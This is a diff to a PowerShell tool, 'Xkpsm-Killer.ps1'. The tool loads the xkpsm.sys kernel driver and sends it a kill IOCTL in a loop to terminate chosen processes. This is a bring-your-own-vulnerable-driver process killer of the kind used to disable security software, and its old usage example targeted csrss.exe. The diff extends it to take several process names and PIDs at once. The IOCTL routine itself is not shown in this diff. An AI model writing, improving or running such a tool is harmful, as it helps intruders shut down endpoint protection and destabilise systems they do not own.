@@ -12,22 +12,32 @@
 
     Requires Administrator privileges and SeLoadDriverPrivilege.
 .PARAMETER ProcessName
-    Name of the target process (e.g., "notepad.exe" or "notepad").
+    Name(s) of target process(es) (e.g., "notepad.exe" or "notepad").
+    Accepts multiple values: -ProcessName notepad.exe,chrome.exe
+.PARAMETER ProcessId
+    PID(s) of target process(es). Accepts multiple values: -ProcessId 1234,5678
 .PARAMETER DriverPath
     Optional full path to xkpsm.sys. Defaults to .\xkpsm.sys in the
     current working directory.
 .EXAMPLE
     .\Xkpsm-Killer.ps1 -ProcessName notepad.exe
 .EXAMPLE
-    .\Xkpsm-Killer.ps1 -ProcessName csrss.exe -DriverPath C:\tools\xkpsm.sys
+    .\Xkpsm-Killer.ps1 -ProcessName notepad.exe,chrome.exe
+.EXAMPLE
+    .\Xkpsm-Killer.ps1 -ProcessId 1234,5678
+.EXAMPLE
+    .\Xkpsm-Killer.ps1 -ProcessName notepad.exe -ProcessId 1234
 .NOTES
     Driver: xkpsm.sys (JiranJikyosoft X-Keeper)
     SHA256: 28c5bb735f9fc38e0ebd366978898f0cfcd455e4ff8bf1a321768b09e01ee84d
 #>
 
 param(
-    [Parameter(Mandatory = $true)]
-    [string]$ProcessName,
+    [Parameter(Mandatory = $false)]
+    [string[]]$ProcessName,
+
+    [Parameter(Mandatory = $false)]
+    [uint32[]]$ProcessId,
 
     [string]$DriverPath
 )
@@ -133,15 +143,34 @@ function Send-KillIoctl {
 }
 
 # ============================================================================
-# Helper: Find process by name
+# Helper: Resolve running processes matching targets
 # ============================================================================
-function Find-Process {
-    param([string]$Name)
-    try {
-        return Get-Process -Name $Name -ErrorAction Stop | Select-Object -First 1
-    } catch {
-        return $null
+function Get-TargetProcesses {
+    param([string[]]$Names, [uint32[]]$Pids)
+    $result = @()
+
+    if ($Names) {
+        foreach ($name in $Names) {
+            Get-Process -Name $name -ErrorAction SilentlyContinue | ForEach-Object {
+                $result += $_
+            }
+        }
     }
+
+    if ($Pids) {
+        foreach ($id in $Pids) {
+            Get-Process -Id $id -ErrorAction SilentlyContinue | ForEach-Object {
+                $result += $_
+            }
+        }
+    }
+
+    $result | Select-Object -Unique -Property Id
+}
+
+if (-not $ProcessName -and -not $ProcessId) {
+    Write-Error "At least one of -ProcessName or -ProcessId must be specified."
+    exit 1
 }
 
 # ============================================================================
@@ -194,14 +223,19 @@ try {
 # ============================================================================
 # Monitor and kill loop
 # ============================================================================
-$ProcName = $ProcessName -replace '\.exe$', ''
-Write-Host "[*] Monitoring for process: $ProcessName (Press Ctrl+C to stop)"
+$NameTargets = if ($ProcessName) { $ProcessName -replace '\.exe$', '' } else { @() }
+$PidTargets  = if ($ProcessId) { $ProcessId } else { @() }
+
+$targetDesc = @()
+if ($NameTargets) { $targetDesc += "name: $($NameTargets -join ', ')" }
+if ($PidTargets)  { $targetDesc += "PID: $($PidTargets -join ', ')" }
+Write-Host "[*] Monitoring for $($targetDesc -join '; ') (Press Ctrl+C to stop)"
 
 try {
     while ($true) {
-        $proc = Find-Process -Name $ProcName
-        if ($proc) {
-            Write-Host "[+] Killing PID $($proc.Id) ($ProcessName)"
+        $procs = Get-TargetProcesses -Names $NameTargets -Pids $PidTargets
+        foreach ($proc in $procs) {
+            Write-Host "[+] Killing PID $($proc.Id) ($($proc.Name))"
             Send-KillIoctl -TargetPid $proc.Id
         }
         Start-Sleep -Milliseconds $MonitorIntervalMs
